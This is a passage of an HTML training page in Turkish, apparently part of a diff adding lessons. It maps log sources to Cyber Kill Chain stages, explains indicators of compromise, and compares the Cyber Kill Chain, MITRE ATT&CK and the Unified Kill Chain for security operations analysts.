+<div class="markdown-table" tabindex="0" role="region" aria-label="Ders tablosu"><table><thead><tr><th style="text-align: left;">Log Kaynağı</th><th style="text-align: left;">İlgili Kill Chain Aşaması</th><th style="text-align: left;">Örnek Tespit</th></tr></thead><tbody><tr><td style="text-align: left;"><strong>Web Proxy / Firewall</strong></td><td style="text-align: left;">Delivery, C2</td><td style="text-align: left;">Zararlı domain ziyareti, C2 beaconing.</td></tr><tr><td style="text-align: left;"><strong>Email Gateway</strong></td><td style="text-align: left;">Delivery</td><td style="text-align: left;">Phishing maili, zararlı ek.</td></tr><tr><td style="text-align: left;"><strong>EDR / Antivirus</strong></td><td style="text-align: left;">Exploitation, Installation</td><td style="text-align: left;">Bellek taşması, Registry değişikliği.</td></tr><tr><td style="text-align: left;"><strong>DNS Server</strong></td><td style="text-align: left;">Recon, Delivery, C2, Actions</td><td style="text-align: left;">DGA domainleri, DNS Tunneling.</td></tr><tr><td style="text-align: left;"><strong>Active Directory</strong></td><td style="text-align: left;">Recon, Actions</td><td style="text-align: left;">Brute Force, Pass the Hash, Yetki yükseltme.</td></tr></tbody></table></div>
+<h2 id="baslik-11" tabindex="-1">Indicators of Compromise (IoC) - Uzlaşma Göstergeleri</h2>
+<p>Her saldırı arkasında iz bırakır. Bu izlere IoC denir.</p>
+<ul>
+<li><strong>Hash:</strong> Zararlı dosyanın MD5/SHA256 özeti.</li>
+<li><strong>IP Adresi:</strong> C2 sunucusu veya saldırganın IP'si.</li>
+<li><strong>Domain:</strong> Phishing veya C2 domaini.</li>
+<li><strong>Network/Host Artifacts:</strong> Kayıt defteri anahtarı, dosya ismi, Mutex değeri.</li>
+</ul>
+<p>Savunmacılar, tespit ettikleri bu IoC'leri güvenlik cihazlarına (SIEM, Firewall) girerek otomatik engelleme sağlarlar.</p></div>
+</article>
+<article class="lesson-article"><header class="lesson-heading"><div class="course-kicker">Bölüm 10 / 10</div><h1>Cyber Kill Chain vs MITRE ATT&amp;CK</h1></header><div class="training-markdown"><p>Siber güvenlik operasyonlarında en sık kullanılan iki model <strong>Lockheed Martin Cyber Kill Chain</strong> ve <strong>MITRE ATT&amp;CK</strong> çerçeveleridir. Her ikisi de saldırıları anlamak için kullanılır ancak yaklaşımları ve detay seviyeleri farklıdır. Bu bölümde, bu iki modelin farklarını, benzerliklerini ve birlikte nasıl kullanılabileceklerini inceleyeceğiz.</p>
+<h2 id="baslik-1" tabindex="-1">Karşılaştırma Tablosu</h2>
+<div class="markdown-table" tabindex="0" role="region" aria-label="Ders tablosu"><table><thead><tr><th style="text-align: left;">Özellik</th><th style="text-align: left;">Cyber Kill Chain</th><th style="text-align: left;">MITRE ATT&amp;CK</th></tr></thead><tbody><tr><td style="text-align: left;"><strong>Yapı</strong></td><td style="text-align: left;">7 Doğrusal Aşama</td><td style="text-align: left;">Matris (Taktikler ve Teknikler)</td></tr><tr><td style="text-align: left;"><strong>Odak</strong></td><td style="text-align: left;">Yüksek seviyeli süreç ve önleme</td><td style="text-align: left;">Davranışsal teknikler ve tespit</td></tr><tr><td style="text-align: left;"><strong>Kapsam</strong></td><td style="text-align: left;">Dışarıdan içeriye sızma (Perimeter)</td><td style="text-align: left;">Sızma sonrası içerideki hareketler (Post-Exploitation)</td></tr><tr><td style="text-align: left;"><strong>Esneklik</strong></td><td style="text-align: left;">Katı ve sıralı</td><td style="text-align: left;">Modüler ve sırasız</td></tr><tr><td style="text-align: left;"><strong>Amaç</strong></td><td style="text-align: left;">Stratejik savunma planlaması</td><td style="text-align: left;">Taktiksel analiz ve Threat Hunting</td></tr></tbody></table></div>
+<h2 id="baslik-2" tabindex="-1">MITRE ATT&amp;CK Nedir?</h2>
+<p>MITRE ATT&amp;CK (Adversarial Tactics, Techniques, and Common Knowledge), gerçek dünyadaki gözlemlere dayanan, saldırgan davranışlarının küresel bir bilgi tabanıdır.</p>
+<ul>
+<li><strong>Tactics (Taktikler):</strong> Saldırganın amacı (NEDEN?). Örn: Initial Access (İlk Erişim), Persistence (Kalıcılık).</li>
+<li><strong>Techniques (Teknikler):</strong> Saldırganın amacına nasıl ulaştığı (NASIL?). Örn: Phishing, Registry Run Keys.</li>
+<li><strong>Procedures (Prosedürler):</strong> Spesifik uygulama detayları (APT28 grubu bu tekniği şöyle kullanır).</li>
+</ul>
+<h2 id="baslik-3" tabindex="-1">Birlikte Kullanım</h2>
+<p>Modern bir SOC, bu iki modeli birbirini tamamlayacak şekilde kullanmalıdır.</p>
+<ol>
+<li>
+<p><strong>Stratejik Bakış (Cyber Kill Chain):</strong>
+Yöneticiler ve CISO seviyesi için uygundur. "Saldırıyı hangi aşamada durdurduk?" sorusuna basit cevap verir.</p>
+<ul>
+<li>Örnek Rapor: "Geçen ay 50 saldırıyı İletim (Delivery) aşamasında, 2 saldırıyı C2 aşamasında engelledik."</li>
+</ul>
+</li>
+<li>
+<p><strong>Operasyonel/Taktiksel Bakış (MITRE ATT&amp;CK):</strong>
+Analistler, Threat Hunter'lar ve Incident Responder'lar için uygundur.</p>
+<ul>
+<li>Örnek Analiz: "Saldırgan 'Initial Access' taktiği için 'T1566 Phishing' tekniğini kullandı, ardından 'Privilege Escalation' için 'T1055 Process Injection' tekniğini uyguladı."</li>
+</ul>
+</li>
+</ol>
+<h3 id="baslik-4" tabindex="-1">Eşleştirme Örneği</h3>
+<p>Cyber Kill Chain'in aşamaları, MITRE ATT&amp;CK Taktikleri ile kabaca şu şekilde eşleşir:</p>
+<ul>
+<li><strong>Reconnaissance</strong> -&gt; <em>Reconnaissance / Resource Development</em></li>
+<li><strong>Weaponization</strong> -&gt; <em>Resource Development</em></li>
+<li><strong>Delivery</strong> -&gt; <em>Initial Access</em></li>
+<li><strong>Exploitation</strong> -&gt; <em>Execution</em></li>
+<li><strong>Installation</strong> -&gt; <em>Persistence / Defense Evasion</em></li>
+<li><strong>Command &amp; Control</strong> -&gt; <em>Command and Control</em></li>
+<li><strong>Actions on Objectives</strong> -&gt; <em>Exfiltration / Impact / Collection</em></li>
+</ul>
+<h2 id="baslik-5" tabindex="-1">Unified Kill Chain</h2>
+<p>Cyber Kill Chain'in modern saldırıları (özellikle bulut ve iç tehditler) kapsamakta yetersiz kalması ve "doğrusal" yapısının eleştirilmesi üzerine, Paul Pols tarafından <strong>Unified Kill Chain (Birleşik Öldürme Zinciri)</strong> modeli geliştirilmiştir. Bu model, MITRE ATT&amp;CK ve Cyber Kill Chain'i birleştirerek 18 aşamalı daha kapsamlı bir döngü sunar.</p>
+<p>Unified Kill Chain, saldırıyı üç ana faza ayırır:</p>
+<ol>
+<li><strong>In (Giriş):</strong> Hedef sisteme erişim sağlama.</li>
+<li><strong>Through (İlerleme):</strong> Ağ içinde yetki yükseltme ve yayılma.</li>
+<li><strong>Out (Çıkış):</strong> Amaca ulaşma ve izleri silme.</li>
+</ol>
+<h2 id="baslik-6" tabindex="-1">Sonuç</h2>
+<p>Siber güvenlikte "tek bir doğru model" yoktur. Cyber Kill Chain, savunma mimarisini kurgulamak için mükemmel bir temeldir ("Defans derinliği oluşturmalıyız"). MITRE ATT&amp;CK ise bu mimari üzerindeki boşlukları bulmak ve saldırgan davranışlarını detaylı analiz etmek için vazgeçilmez bir ansikopedidir. Profesyonel bir analist, her iki modele de hakim olmalıdır.</p></div>
+</article>
+
+      <script src="../assets/app.js"></script>
+</body>
+</html>
